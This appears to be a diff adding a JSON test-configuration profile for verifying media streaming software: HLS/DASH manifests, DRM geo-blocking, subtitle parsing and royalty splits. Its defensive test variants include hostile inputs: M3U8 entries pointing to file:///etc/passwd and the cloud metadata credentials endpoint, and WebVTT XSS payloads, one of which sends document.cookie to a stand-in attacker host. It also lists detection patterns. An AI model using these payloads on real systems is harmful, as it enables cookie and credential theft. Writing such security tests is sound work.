@@ -1,0 +1,212 @@
+{
+  "id": "media-content",
+  "display_name": "Media / Video Streaming / DRM / Content Rights",
+  "description": "Verification adapter for HLS/DASH manifests, FFmpeg transcoding, DRM entitlement & geo-blocking, subtitle timing, and royalty accounting.",
+  "detection_hints": [
+    "ffmpeg",
+    "hls",
+    "m3u8",
+    "mpd",
+    "widevine",
+    "fairplay",
+    "drm",
+    "vtt",
+    "srt",
+    "royalty"
+  ],
+  "default_commands": {
+    "fast": "python -m pytest -x -q",
+    "regression": "python -m pytest -q",
+    "stress": "builtin",
+    "lint": "ruff check ."
+  },
+  "required_invariants": [
+    "Entitlement & geo-license enforcement: playback token/manifest never issues for expired rights, blocked regions, or concurrent-stream cap overflow",
+    "HLS/DASH manifest integrity: EXT-X-TARGETDURATION >= ceil(max EXTINF), segment sequence monotonic, and zero path traversal in URIs",
+    "Subtitle & caption parsing (SRT/WebVTT): timestamps monotonic (start < end), UTF-8 clean, and HTML/script tags stripped against XSS",
+    "Royalty & ad-revenue split conservation: sum(creator + licensor + platform shares) == gross_distributable_minor_units exactly",
+    "Transcode/probe pipeline guards zero-duration/corrupt headers, rejects untrusted playlist SSRF URLs, and bounds worker memory/timeouts"
+  ],
+  "domain_hazards": [
+    "FFmpeg / HLS M3U8 SSRF or local file read via malicious #EXTINF URI pointing to http://169.254.169.254 or file:///etc/passwd",
+    "Geo-block or DRM license window bypass via missing country check on sibling CDN signed-URL endpoint",
+    "XSS payload inside WebVTT/SRT subtitle cue rendered unsanitized into web/TV video player overlay",
+    "Out-of-order PTS/DTS timestamps or negative duration crashing HLS packager / scrubber UI",
+    "Floating-point royalty split losing or inventing pennies across millions of stream plays"
+  ],
+  "optimization_signals": [
+    "Probe media metadata via single ffprobe JSON pass and reuse segment keyframes without full re-decode",
+    "Cache CDN-signed entitlement tokens with short jittered TTL and invalidate immediately on license revocation",
+    "Stream subtitle/manifest parsing line-by-line rather than loading multi-MB cue files as DOM trees"
+  ],
+  "universal_checks": [
+    "metamorphic",
+    "conservation_round_trip",
+    "differential_oracle",
+    "chaos_fuzz",
+    "golden_master"
+  ],
+  "default_min_variants": 100000,
+  "terminology": [
+    {
+      "term": "hls_m3u8_ssrf_guard",
+      "canonical_class": "manifest_uri_security",
+      "aliases": ["chống SSRF danh sách phát HLS", "M3U8 local file read", "EXT-X-KEY URI check", "safe playlist parser"],
+      "definition": "Restricting HLS/DASH segment and key URIs strictly to allowlisted CDN origins and blocking file:// or private IP metadata endpoints.",
+      "validation_rules": [
+        "reject_file_scheme_and_private_ips",
+        "segment_uri_matches_allowlisted_cdn_host"
+      ],
+      "negative_examples": ["HTML audio playlist widget", "YouTube watch later list"]
+    },
+    {
+      "term": "geo_drm_entitlement",
+      "canonical_class": "playback_rights_guard",
+      "aliases": ["kiểm tra bản quyền vùng địa lý", "DRM license window", "concurrent stream limit", "territory block"],
+      "definition": "Enforcing territory allowlist, active license window [start, end), subscription tier, and max concurrent streams on every playback endpoint.",
+      "validation_rules": [
+        "territory_in_licensed_regions",
+        "active_streams <= max_concurrent_devices"
+      ],
+      "negative_examples": ["software MIT license file", "driver license OCR"]
+    },
+    {
+      "term": "subtitle_xss_and_timing",
+      "canonical_class": "caption_safety",
+      "aliases": ["làm sạch phụ đề WebVTT SRT", "subtitle cue timing", "monotonic VTT cues", "caption XSS strip"],
+      "definition": "Validating WebVTT/SRT cue start < end timestamps and stripping dangerous HTML tags/event handlers before player overlay rendering.",
+      "validation_rules": [
+        "cue_start_ms < cue_end_ms",
+        "strip_script_onerror_and_javascript_from_cues"
+      ],
+      "negative_examples": ["article subheading title", "book subtitle field"]
+    },
+    {
+      "term": "royalty_split_conservation",
+      "canonical_class": "creator_payout_conservation",
+      "aliases": ["bảo toàn chia sẻ doanh thu bản quyền", "royalty share conservation", "ad revenue split", "residual allocation"],
+      "definition": "Allocating creator, rightsholder, and platform royalty shares in integer minor units so distributed amounts sum exactly to net revenue.",
+      "validation_rules": [
+        "sum(shares) == net_revenue_minor",
+        "each_share >= 0"
+      ],
+      "negative_examples": ["royalty-free stock icon", "UI grid column split"]
+    },
+    {
+      "term": "pts_dts_duration_bounds",
+      "canonical_class": "media_timeline_integrity",
+      "aliases": ["tính hợp lệ thời lượng khung hình", "PTS DTS monotonic", "EXT-X-TARGETDURATION", "zero duration video"],
+      "definition": "Guarding media duration > 0, finite frame rates, and monotonic presentation timestamps during transcode and manifest packaging.",
+      "validation_rules": [
+        "duration_ms > 0 and finite",
+        "target_duration >= max_segment_duration"
+      ],
+      "negative_examples": ["CSS transition duration", "JWT token duration"]
+    }
+  ],
+  "horizontal_variants": [
+    {
+      "axis": "terminology",
+      "pattern_name": "all_playback_endpoints_rights_parity",
+      "base_input": "issue_vod_stream_url(user, asset_id, country)",
+      "variants": [
+        "issue_live_tv_stream_url(user, channel_id, country)",
+        "issue_drm_license_challenge(user, asset_id, country)",
+        "issue_offline_download_token(user, asset_id, country)"
+      ],
+      "expected_behavior": "Every playback/DRM/download endpoint enforces territory blocks, license expiry, and concurrent-device limits symmetrically."
+    },
+    {
+      "axis": "structural",
+      "pattern_name": "malicious_m3u8_and_xss_subtitles",
+      "base_input": "#EXTM3U\n#EXTINF:6.0,\nhttps://cdn.example.com/seg0.ts",
+      "variants": [
+        "#EXTM3U\n#EXTINF:6.0,\nfile:///etc/passwd",
+        "#EXTM3U\n#EXT-X-KEY:METHOD=AES-128,URI=\"http://169.254.169.254/latest/meta-data/\"",
+        "WEBVTT\n\n00:00:01.000 --> 00:00:03.000\n<img src=x onerror=alert(1)>Phụ đề"
+      ],
+      "expected_behavior": "Manifest parser blocks local file/metadata URIs; subtitle parser strips <img onerror> XSS while keeping Vietnamese text."
+    },
+    {
+      "axis": "boundary",
+      "pattern_name": "corrupt_duration_and_royalty_rounding",
+      "base_input": "{\"duration_s\": 120.5, \"net_minor\": 1000, \"weights\": [0.5, 0.3, 0.2]}",
+      "variants": [
+        "{\"duration_s\": 0.0, \"net_minor\": 100, \"weights\": [0.3333, 0.3333, 0.3334]}",
+        "{\"duration_s\": -5.0, \"net_minor\": 1, \"weights\": [0.5, 0.5]}",
+        "{\"duration_s\": \"NaN\", \"net_minor\": -100, \"weights\": [0.7, 0.5]}"
+      ],
+      "expected_behavior": "Reject <=0/NaN duration, negative revenue, or weights != 1.0; conserve 100% of odd-penny royalty splits."
+    },
+    {
+      "axis": "linguistic",
+      "pattern_name": "vietnamese_subtitles_bom_and_cues",
+      "base_input": "00:00:01,000 --> 00:00:04,000\nXin chào các bạn!",
+      "variants": [
+        "\ufeff00:00:01,000 --> 00:00:04,000\nXin chào các bạn!",
+        "00:00:05,000 --> 00:00:02,000\nInverted cue",
+        "00:00:01.000 --> 00:00:02.000\nLời\u200b thoại\u00a0tiếng Việt"
+      ],
+      "expected_behavior": "Subtitle parser strips BOM and zero-width anomalies cleanly and rejects inverted end < start cues."
+    }
+  ],
+  "extreme_scenarios": [
+    {
+      "id": "med_ext_01",
+      "title": "Malicious M3U8 Exfiltrating Cloud Metadata via FFmpeg",
+      "trigger": "User uploads HLS playlist containing #EXTINF pointing to http://169.254.169.254/ or file:///etc/passwd",
+      "absurd_input": {
+        "manifest_uri": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "protocol": "hls_ingest"
+      },
+      "expected_invariant": "Transcode ingest validates every playlist segment/key URI against public allowlisted schemes/hosts before invoking FFmpeg."
+    },
+    {
+      "id": "med_ext_02",
+      "title": "XSS Embedded Inside WebVTT Subtitle Cue on Smart TV / Web",
+      "trigger": "Uploaded .vtt subtitle contains <script> or <svg onload=...> rendered via innerHTML overlay",
+      "absurd_input": {
+        "cue_text": "<svg/onload=fetch('https://evil.example/?c='+document.cookie)>",
+        "format": "webvtt"
+      },
+      "expected_invariant": "Subtitle sanitizer strips unsafe HTML/event attributes and renders captions via textContent or strict allowlist."
+    },
+    {
+      "id": "med_ext_03",
+      "title": "Sibling Offline-Download Endpoint Bypassing Geo-Block",
+      "trigger": "VOD streaming checks country=='VN', but sibling /download/token endpoint skips territory check",
+      "absurd_input": {
+        "entity": "issue_offline_download_token",
+        "user_country": "US",
+        "licensed_countries": ["VN"]
+      },
+      "expected_invariant": "All playback/DRM/download endpoints share identical geo-license and expiry checks."
+    },
+    {
+      "id": "med_ext_04",
+      "title": "1-Cent Stream Royalty Split Losing 33% on Micro-Payouts",
+      "trigger": "1-minor-unit micro-play split 50/30/20 rounds all 3 parties to 0 -> 100% revenue vanishes",
+      "absurd_input": {
+        "gross_minor": 1,
+        "shares": [0.5, 0.3, 0.2]
+      },
+      "expected_invariant": "Royalty allocator uses deterministic remainder distribution so sum(allocated) == gross_minor exactly."
+    }
+  ],
+  "entity_families": [
+    {
+      "id": "med_playback_issuers",
+      "family_name": "Playback & Rights Issuers (VOD / LiveTV / DRM / Offline)",
+      "example_entities": ["issue_vod_stream_url", "issue_live_tv_stream_url", "issue_offline_download_token"],
+      "shared_invariant": "Every playback issuer enforces territory restrictions, license expiry, and concurrent-stream caps.",
+      "anti_pattern_regex": "ffmpeg.*-protocol_whitelist\\s+all"
+    },
+    {
+      "id": "med_parsers_and_royalties",
+      "family_name": "Manifest/Subtitle Parsers & Royalty Calculators",
+      "example_entities": ["parse_m3u8_manifest", "parse_webvtt_cues", "allocate_royalty_shares"],
+      "shared_invariant": "All parsers block SSRF/XSS and royalty calculators conserve integer minor units without float drift.",
+      "anti_pattern_regex": "innerHTML\\s*=|\\bfloat\\("
+    }
+  ]
+}
